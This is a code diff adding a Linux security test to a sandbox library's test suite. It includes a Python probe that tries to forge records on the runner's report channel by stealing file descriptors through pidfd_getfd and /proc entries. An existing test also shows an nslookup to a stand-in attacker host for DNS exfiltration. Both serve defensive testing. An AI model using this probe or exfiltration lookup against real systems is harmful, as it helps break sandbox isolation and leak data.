@@ -18,6 +18,7 @@ import { SaferExec } from '../npm/src/index.js';
 import { homedir, tmpdir } from 'node:os';
 import { realpathSync, mkdtempSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
 import { join } from 'node:path';
+import { spawnSync } from 'node:child_process';
 
 describe('Security Tests', () => {
   describe('File read isolation', () => {
@@ -621,5 +622,65 @@ describe('Security Tests', () => {
         .run('nslookup', ['malicious-exfiltrate.attacker.com']);
       strict.notEqual(result.exitCode, 0, 'DNS query lookup should fail when network is disabled');
     });
+  });
+
+  describe('Report channel forgery (Linux)', () => {
+    // The workload shares a PID namespace with the PID 1 reaper. A forged
+    // record on the report channel would be believed by the runner, so the
+    // channel must not be reachable from the workload by any route: not as a
+    // /proc/<pid>/fd entry, not copied out with pidfd_getfd.
+    const python = spawnSync('python3', ['--version']);
+    const canRun = process.platform === 'linux' && python.status === 0;
+    const probe = `
+import ctypes, os
+libc = ctypes.CDLL(None, use_errno=True)
+msg = (b'{"message":{"level":"error","text":"FORGED-MESSAGE"}}\\n'
+       b'{"result":"FSDIFF","data":{"forged":true}}\\n'
+       b'{"audit":{"type":"lib-load","target":"FORGED-AUDIT"}}\\n')
+wrote = 0
+pids = [int(p) for p in os.listdir('/proc') if p.isdigit()]
+for pid in sorted(set(pids + [1])):
+    if pid == os.getpid():
+        continue
+    pfd = libc.syscall(434, pid, 0)
+    if pfd >= 0:
+        for n in range(3, 20):
+            fd = libc.syscall(438, pfd, n, 0)
+            if fd >= 0:
+                try:
+                    os.write(fd, msg); wrote += 1
+                except OSError:
+                    pass
+                os.close(fd)
+        os.close(pfd)
+    for n in range(3, 20):
+        try:
+            fd = os.open('/proc/%d/fd/%d' % (pid, n), os.O_WRONLY | os.O_NONBLOCK)
+            os.write(fd, msg); wrote += 1
+            os.close(fd)
+        except OSError:
+            pass
+print('wrote', wrote)
+`;
+
+    for (const reaper of [true, false]) {
+      it(`cannot write records of its own (useReaper=${reaper})`, { skip: !canRun }, async () => {
+        const sandbox = new SaferExec()
+          .readPaths('/proc')
+          .readPaths('/usr')
+          .enableAudit();
+        if (reaper) {
+          sandbox.useReaper();
+        }
+        const result = await sandbox.run('python3', ['-c', probe]);
+        const everything = JSON.stringify({
+          messages: result.messages ?? [],
+          fsDiff: result.fsDiff ?? null,
+          audit: result.auditLog ?? [],
+        });
+        strict.ok(!everything.includes('FORGED'), `forged record accepted: ${everything}`);
+        strict.match(result.stdout, /wrote 0/, `the probe reached a channel: ${result.stdout} ${result.stderr}`);
+      });
+    }
   });
 });
